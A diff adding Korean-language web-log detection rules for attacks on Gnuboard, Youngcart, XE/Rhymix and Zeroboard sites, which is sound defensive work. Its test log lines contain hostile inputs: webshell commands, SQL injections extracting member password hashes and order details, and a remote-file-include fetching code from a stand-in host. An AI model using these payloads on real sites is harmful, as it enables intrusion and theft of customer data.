@@ -1,0 +1,302 @@
+# 국내 CMS·쇼핑몰(그누보드5/4, 영카트, XE·라이믹스, 제로보드) 대상 공격 — 웹 접근 로그
+# 필드: cs-method, cs-uri(디코딩된 전체), cs-uri-stem(? 앞), cs-uri-query, sc-status, cs-user-agent
+# 그누보드 업로드 폴더: /data/file/<게시판>/, 에디터 이미지: /data/editor/<연월>/, 세션: /data/session/
+# 영카트 상품 이미지: /data/item/, XE·라이믹스 첨부: /files/attach/
+area: network-korea
+x_php: &php ['.php', '.php3', '.php4', '.php5', '.php7', '.phtml', '.phar', '.pht', '.inc', '.phps']
+defaults:
+  logsource: {category: webserver}
+  tags: [sels.korea]
+rules:
+  - key: gnuboard-data-file-php-request
+    title: 그누보드 게시판 첨부 폴더(/data/file)의 PHP 파일이 호출됨
+    description: 게시판 첨부파일이 저장되는 /data/file/ 아래 PHP 파일에 요청이 들어왔다. 정상 첨부파일은 이미지·문서뿐이므로 업로드 취약점으로 올린 웹셸을 실행하는 정황이다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003, attack.initial_access, attack.t1190]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_path: {cs-uri-stem|contains: '/data/file/'}
+      sel_ext: {cs-uri-stem|endswith: *php}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '203.0.113.160 - - [04/Dec/2026:10:00:00 +0900] "GET /data/file/free/3a9f2c1b_x.php?cmd=whoami HTTP/1.1" 200 12 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.172 - - [04/Dec/2026:10:00:00 +0900] "GET /data/file/gallery/caac493bf20739201b2a.jpg HTTP/1.1" 200 7947 "https://www.example.com/bbs/board.php?bo_table=gallery" "Mozilla/5.0"'
+
+  - key: gnuboard-data-editor-php-request
+    title: 그누보드 에디터 이미지 폴더(/data/editor)의 PHP 파일이 호출됨
+    description: 스마트에디터·CHEditor 가 이미지를 저장하는 /data/editor/ 아래 PHP 파일에 요청이 들어왔다. 에디터 업로드 취약점으로 심은 웹셸 실행이 의심된다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003, attack.initial_access, attack.t1190]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_path: {cs-uri-stem|contains: '/data/editor/'}
+      sel_ext: {cs-uri-stem|endswith: *php}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '198.51.100.161 - - [04/Dec/2026:10:00:00 +0900] "POST /data/editor/2612/b7e1d0_1733.phtml HTTP/1.1" 200 341 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.50 - - [04/Dec/2026:10:00:00 +0900] "GET /data/editor/2612/b7e1d0_1733.png HTTP/1.1" 200 34112 "https://www.example.com/bbs/board.php?bo_table=notice&wr_id=3" "Mozilla/5.0"'
+
+  - key: gnuboard-data-misc-php-request
+    title: 그누보드 데이터 폴더(/data/tmp·cache·member 등)의 PHP 파일이 호출됨
+    description: 그누보드가 임시파일·캐시·회원 이미지를 두는 /data/ 하위 폴더의 PHP 파일에 요청이 들어왔다. 이 폴더들은 웹으로 PHP 를 실행할 일이 없어 웹셸 업로드가 의심된다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_path:
+        cs-uri-stem|contains: ['/data/tmp/', '/data/cache/', '/data/member/', '/data/member_image/', '/data/content/', '/data/faq/', '/data/banner/', '/data/log/', '/data/qa/']
+      sel_ext: {cs-uri-stem|endswith: *php}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '203.0.113.162 - - [04/Dec/2026:10:00:00 +0900] "GET /data/member_image/ad/admin.php HTTP/1.1" 200 88 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.51 - - [04/Dec/2026:10:00:00 +0900] "GET /data/member_image/ki/kimsu.gif HTTP/1.1" 200 2200 "-" "Mozilla/5.0"'
+
+  - key: gnuboard-session-dir-access
+    title: 그누보드 세션 저장 폴더(/data/session)에 웹 요청이 들어옴
+    description: 로그인 세션 파일이 저장되는 /data/session/ 에 직접 요청이 들어왔다. 세션 파일을 읽어 관리자 로그인을 가로채려는 시도이거나 폴더가 노출된 상태다.
+    level: medium
+    tags: [attack.credential_access, attack.t1539]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel: {cs-uri-stem|contains: '/data/session/'}
+      condition: sel
+    tests:
+      match:
+        - web: '198.51.100.163 - - [04/Dec/2026:10:00:00 +0900] "GET /data/session/sess_9a8b7c6d5e4f3a2b1c0d HTTP/1.1" 200 410 "-" "python-requests/2.31"'
+      nomatch:
+        - web: '192.0.2.52 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/board.php?bo_table=free HTTP/1.1" 200 4100 "-" "Mozilla/5.0"'
+
+  - key: gnuboard-dbconfig-backup-probe
+    title: 그누보드 DB 설정 파일(dbconfig.php) 백업본을 찾는 요청
+    description: dbconfig.php.bak·dbconfig.php~ 처럼 DB 접속 정보가 든 설정 파일의 백업본을 요청했다. 백업본은 PHP 로 실행되지 않고 내용이 그대로 보여 DB 계정이 유출된다.
+    level: medium
+    tags: [attack.credential_access, attack.t1552.001, attack.reconnaissance, attack.t1595.003]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel: {cs-uri-stem|contains: ['dbconfig.php', 'dbconfig.inc']}
+      filter_exact: {cs-uri-stem|endswith: ['dbconfig.php', 'dbconfig.inc.php']}
+      condition: sel and not filter_exact
+    tests:
+      match:
+        - web: '203.0.113.164 - - [04/Dec/2026:10:00:00 +0900] "GET /data/dbconfig.php.bak HTTP/1.1" 200 512 "-" "Mozilla/5.0"'
+        - web: '203.0.113.164 - - [04/Dec/2026:10:00:00 +0900] "GET /data/dbconfig.php~ HTTP/1.1" 404 120 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '203.0.113.164 - - [04/Dec/2026:10:00:00 +0900] "GET /data/dbconfig.php HTTP/1.1" 200 0 "-" "Mozilla/5.0"'
+
+  - key: gnuboard-install-page-reaccess
+    title: 운영 중인 그누보드 사이트의 설치(install) 페이지에 접근함
+    description: 그누보드 설치 화면(/install/)에 요청이 들어왔다. 설치 폴더를 지우지 않으면 공격자가 재설치로 관리자 계정·DB 설정을 덮어써 사이트를 장악할 수 있다.
+    level: medium
+    tags: [attack.initial_access, attack.t1190]
+    falsepositives: [처음 사이트를 설치하는 작업 중인 경우]
+    detection:
+      sel:
+        cs-uri-stem|endswith: ['/install/', '/install/index.php', '/install/install_config.php', '/install/install_db.php', '/install/install.php']
+      condition: sel
+    tests:
+      match:
+        - web: '198.51.100.165 - - [04/Dec/2026:10:00:00 +0900] "POST /install/install_db.php HTTP/1.1" 200 2048 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.53 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/content.php?co_id=install_guide HTTP/1.1" 200 4100 "-" "Mozilla/5.0"'
+
+  - key: gnuboard-member-table-in-request
+    title: 웹 요청에 그누보드 회원 테이블 이름(g5_member)이 들어 있음
+    description: 주소나 파라미터에 회원 정보 테이블 이름(g5_member·g4_member)이 들어 있다. 정상 사용자는 테이블 이름을 보낼 일이 없어, SQL 인젝션으로 회원 정보를 빼내려는 시도다.
+    level: high
+    tags: [attack.initial_access, attack.t1190, attack.collection, attack.t1213]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel: {cs-uri|contains: ['g5_member', 'g4_member']}
+      condition: sel
+    tests:
+      match:
+        - web: '203.0.113.166 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/board.php?bo_table=free&sca=1%27%20union%20select%20mb_id,mb_password%20from%20g5_member--%20- HTTP/1.1" 200 4100 "-" "sqlmap/1.8"'
+      nomatch:
+        - web: '192.0.2.54 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/member_confirm.php?url=register_form.php HTTP/1.1" 200 4100 "-" "Mozilla/5.0"'
+
+  - key: gnuboard-sqli-member-password-column
+    title: 그누보드 회원 비밀번호 칼럼(mb_password)을 노린 SQL 인젝션
+    description: 요청에 SELECT·UNION 같은 SQL 문과 회원 비밀번호 칼럼 이름(mb_password)이 함께 들어 있다. 회원 비밀번호 해시를 빼내려는 SQL 인젝션 공격이다.
+    level: high
+    tags: [attack.initial_access, attack.t1190, attack.credential_access, attack.t1555]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_col: {cs-uri|contains: 'mb_password'}
+      sel_sql: {cs-uri|contains: ['select', 'union', 'concat(', 'group_concat', 'extractvalue', 'updatexml']}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '203.0.113.167 - - [04/Dec/2026:10:00:00 +0900] "GET /shop/list.php?ca_id=10%20AND%20extractvalue(1,concat(0x7e,(select%20mb_password%20from%20member%20limit%201))) HTTP/1.1" 500 120 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.55 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/password_lost.php HTTP/1.1" 200 3000 "-" "Mozilla/5.0"'
+
+  - key: youngcart-item-dir-php-request
+    title: 영카트 상품 이미지 폴더(/data/item)의 PHP 파일이 호출됨
+    description: 쇼핑몰 상품 이미지가 저장되는 /data/item/ 아래 PHP 파일에 요청이 들어왔다. 상품 이미지 업로드를 악용해 올린 웹셸이 실행되는 정황이다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003, attack.initial_access, attack.t1190]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_path: {cs-uri-stem|contains: '/data/item/'}
+      sel_ext: {cs-uri-stem|endswith: *php}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '198.51.100.168 - - [04/Dec/2026:10:00:00 +0900] "POST /data/item/1601605672/thumb.php HTTP/1.1" 200 66 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.56 - - [04/Dec/2026:10:00:00 +0900] "GET /data/item/1601605672/thumb-main_400x400.jpg HTTP/1.1" 200 26000 "https://shop.example.com/shop/item.php?it_id=1601605672" "Mozilla/5.0"'
+
+  - key: youngcart-order-table-in-request
+    title: 웹 요청에 영카트 주문 테이블 이름(g5_shop_order)이 들어 있음
+    description: 주소나 파라미터에 주문 정보 테이블 이름(g5_shop_order 등)이 들어 있다. 주문자 이름·주소·연락처를 빼내려는 SQL 인젝션 시도다.
+    level: high
+    tags: [attack.initial_access, attack.t1190, attack.collection, attack.t1213]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel: {cs-uri|contains: ['g5_shop_order', 'g4_shop_order', 'g5_shop_cart']}
+      condition: sel
+    tests:
+      match:
+        - web: '203.0.113.169 - - [04/Dec/2026:10:00:00 +0900] "GET /shop/item.php?it_id=1%27%20union%20select%20od_name,od_tel,od_addr1%20from%20g5_shop_order%23 HTTP/1.1" 200 9000 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.57 - - [04/Dec/2026:10:00:00 +0900] "GET /shop/orderinquiry.php HTTP/1.1" 200 9000 "-" "Mozilla/5.0"'
+
+  - key: xe-files-attach-php-request
+    title: XE·라이믹스 첨부 폴더(/files/attach)의 PHP 파일이 호출됨
+    description: XE·라이믹스가 첨부파일을 저장하는 /files/attach/ 아래 PHP 파일에 요청이 들어왔다. 첨부 업로드 취약점으로 올린 웹셸 실행이 의심된다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003, attack.initial_access, attack.t1190]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_path: {cs-uri-stem|contains: '/files/attach/'}
+      sel_ext: {cs-uri-stem|endswith: *php}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '198.51.100.170 - - [04/Dec/2026:10:00:00 +0900] "GET /files/attach/binaries/123/456/abc.php HTTP/1.1" 200 30 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.58 - - [04/Dec/2026:10:00:00 +0900] "GET /files/attach/images/123/456/photo.jpg HTTP/1.1" 200 30000 "-" "Mozilla/5.0"'
+
+  - key: xe-files-config-direct-access
+    title: XE·라이믹스 설정 폴더(/files/config)에 직접 접근함
+    description: DB 접속 정보가 든 /files/config/ 의 설정 파일을 웹으로 직접 요청했다. 서버 설정이 잘못되면 DB 계정이 그대로 노출될 수 있다.
+    level: medium
+    tags: [attack.credential_access, attack.t1552.001, attack.reconnaissance, attack.t1595.003]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel: {cs-uri-stem|contains: '/files/config/'}
+      condition: sel
+    tests:
+      match:
+        - web: '203.0.113.171 - - [04/Dec/2026:10:00:00 +0900] "GET /files/config/db.config.php HTTP/1.1" 200 0 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.59 - - [04/Dec/2026:10:00:00 +0900] "GET /index.php?mid=board&document_srl=123 HTTP/1.1" 200 9000 "-" "Mozilla/5.0"'
+
+  - key: zeroboard-zb-path-remote-include
+    title: 제로보드 _zb_path 파라미터로 외부 파일 포함(RFI)을 시도함
+    description: 구형 제로보드의 _zb_path 파라미터에 외부 주소를 넣었다. 패치되지 않은 제로보드가 공격자 서버의 PHP 코드를 불러와 실행하게 만드는 오래된 공격이다.
+    level: high
+    tags: [attack.initial_access, attack.t1190, attack.execution, attack.t1059]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_param: {cs-uri-query|contains: '_zb_path='}
+      sel_remote: {cs-uri-query|contains: ['http://', 'https://', 'ftp://', 'php://', 'data:']}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '198.51.100.172 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/outlogin.php?_zb_path=http://203.0.113.200/x.txt? HTTP/1.1" 200 120 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.60 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/zboard.php?id=free&no=12 HTTP/1.1" 200 9000 "-" "Mozilla/5.0"'
+
+  - key: zeroboard-bbs-data-php-request
+    title: 제로보드 첨부 폴더(/bbs/data)의 PHP 파일이 호출됨
+    description: 제로보드·구형 게시판의 첨부 저장 폴더 /bbs/data/ 아래 PHP 파일에 요청이 들어왔다. 첨부 업로드로 올린 웹셸 실행이 의심된다.
+    level: high
+    tags: [attack.persistence, attack.t1505.003]
+    falsepositives: [알려진 오탐 없음]
+    detection:
+      sel_path: {cs-uri-stem|contains: '/bbs/data/'}
+      sel_ext: {cs-uri-stem|endswith: *php}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '203.0.113.173 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/data/free/up.php3 HTTP/1.1" 200 120 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.61 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/data/free/photo.jpg HTTP/1.1" 200 12000 "-" "Mozilla/5.0"'
+
+  - key: korean-portal-bot-spoofed-admin-access
+    title: 네이버·다음 검색봇을 사칭한 접속이 관리자·로그인 페이지를 노림
+    description: User-Agent 가 네이버(Yeti)·다음(Daumoa) 검색로봇인데 관리자 페이지·로그인 처리 주소를 요청했다. 검색로봇은 로그인이나 관리자 화면을 요청하지 않으므로, 봇으로 위장해 차단을 피하려는 공격 도구다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1036, attack.credential_access, attack.t1110]
+    falsepositives: [관리자 페이지 링크가 공개 페이지에 노출돼 실제 검색봇이 따라간 경우 (출발지 IP 확인)]
+    detection:
+      sel_ua: {cs-user-agent|contains: ['Yeti/', 'Daumoa', 'Daum/']}
+      sel_path:
+        - cs-uri-stem|startswith: ['/adm/', '/admin/']
+        - cs-uri-stem|endswith: ['/bbs/login_check.php', '/wp-login.php', '/adm', '/admin']
+        - cs-uri-query|contains: ['module=admin', 'act=procMemberLogin', 'act=dispAdmin']
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '203.0.113.174 - - [04/Dec/2026:10:00:00 +0900] "POST /bbs/login_check.php HTTP/1.1" 302 0 "-" "Mozilla/5.0 (compatible; Yeti/1.1; +https://naver.me/spd)"'
+        - web: '203.0.113.174 - - [04/Dec/2026:10:00:00 +0900] "GET /index.php?module=admin HTTP/1.1" 200 3000 "-" "Mozilla/5.0 (compatible; Daum/4.1; +https://cs.daum.net/faq/15/4118.html?faqId=28966)"'
+      nomatch:
+        - web: '203.0.113.174 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/board.php?bo_table=notice HTTP/1.1" 200 9000 "-" "Mozilla/5.0 (compatible; Yeti/1.1; +https://naver.me/spd)"'
+
+  - key: web-download-korean-pii-named-file
+    title: 고객·회원·개인정보 이름이 붙은 파일이 웹에서 내려받아짐
+    description: 이름에 '회원', '고객', '개인정보', '주민' 이 들어간 엑셀·CSV·SQL·압축 파일이 웹으로 성공적으로 내려받아졌다. 웹 폴더에 남겨 둔 개인정보 파일이 유출되는 정황일 수 있다.
+    level: medium
+    tags: [attack.collection, attack.t1213, attack.exfiltration, attack.t1567]
+    falsepositives: [관리자 화면의 정상 엑셀 내보내기 (관리자 IP 확인)]
+    detection:
+      sel_name: {cs-uri-stem|contains: ['회원', '고객', '개인정보', '주민', '명단']}
+      sel_ext:
+        cs-uri-stem|endswith: ['.xls', '.xlsx', '.csv', '.sql', '.zip', '.7z', '.tar.gz', '.txt', '.db', '.bak', '.cell']
+      sel_ok: {sc-status: [200, 206]}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '198.51.100.175 - - [04/Dec/2026:10:00:00 +0900] "GET /data/%ED%9A%8C%EC%9B%90%EB%AA%85%EB%8B%A8_2026.xlsx HTTP/1.1" 200 482113 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '198.51.100.175 - - [04/Dec/2026:10:00:00 +0900] "GET /data/%ED%9A%8C%EC%9B%90%EB%AA%85%EB%8B%A8_2026.xlsx HTTP/1.1" 404 120 "-" "Mozilla/5.0"'
+        - web: '192.0.2.62 - - [04/Dec/2026:10:00:00 +0900] "GET /bbs/content.php?co_id=privacy HTTP/1.1" 200 9000 "-" "Mozilla/5.0"'
+
+  - key: gnuboard-htaccess-in-upload-dir
+    title: 업로드 폴더(/data)의 .htaccess 파일에 요청이 들어옴
+    description: 그누보드 /data/ 폴더 안의 .htaccess 파일을 요청했다. 공격자가 PHP 실행을 막아 둔 설정을 확인하거나, 자신이 올린 .htaccess 로 이미지 확장자를 PHP 처럼 실행하게 만들었는지 확인하는 정황이다.
+    level: medium
+    tags: [attack.defense_evasion, attack.t1562, attack.persistence, attack.t1505.003]
+    falsepositives: [알려진 오탐 거의 없음]
+    detection:
+      sel_path: {cs-uri-stem|contains: '/data/'}
+      sel_name: {cs-uri-stem|endswith: ['/.htaccess', '/.user.ini']}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '203.0.113.176 - - [04/Dec/2026:10:00:00 +0900] "GET /data/file/free/.htaccess HTTP/1.1" 200 60 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '203.0.113.176 - - [04/Dec/2026:10:00:00 +0900] "GET /data/file/free/htaccess_guide.jpg HTTP/1.1" 200 6000 "-" "Mozilla/5.0"'
+
+  - key: smarteditor2-sample-uploader-request
+    title: 스마트에디터2 예제 업로드 파일(sample 업로더)에 요청이 들어옴
+    description: 스마트에디터2 배포본에 들어 있던 예제 사진 업로드 처리 파일(sample/photo_uploader/file_uploader)을 호출했다. 이 예제 파일이 남아 있으면 확장자 검사 없이 웹셸을 올릴 수 있어 국내 사이트 해킹에 자주 악용됐다.
+    level: medium
+    tags: [attack.initial_access, attack.t1190, attack.persistence, attack.t1505.003]
+    falsepositives: [예제 파일을 그대로 업로드 기능으로 쓰는 사이트 (교체 권장)]
+    detection:
+      sel_ed: {cs-uri-stem|contains: ['smarteditor', 'SmartEditor', 'se2/']}
+      sel_up: {cs-uri-stem|contains: ['/sample/photo_uploader/file_uploader', '/sample/photo_uploader/attach_photo']}
+      condition: all of sel_*
+    tests:
+      match:
+        - web: '198.51.100.177 - - [04/Dec/2026:10:00:00 +0900] "POST /plugin/editor/smarteditor2/sample/photo_uploader/file_uploader.php HTTP/1.1" 200 120 "-" "Mozilla/5.0"'
+      nomatch:
+        - web: '192.0.2.63 - - [04/Dec/2026:10:00:00 +0900] "GET /plugin/editor/smarteditor2/js/service/HuskyEZCreator.js HTTP/1.1" 200 12000 "-" "Mozilla/5.0"'
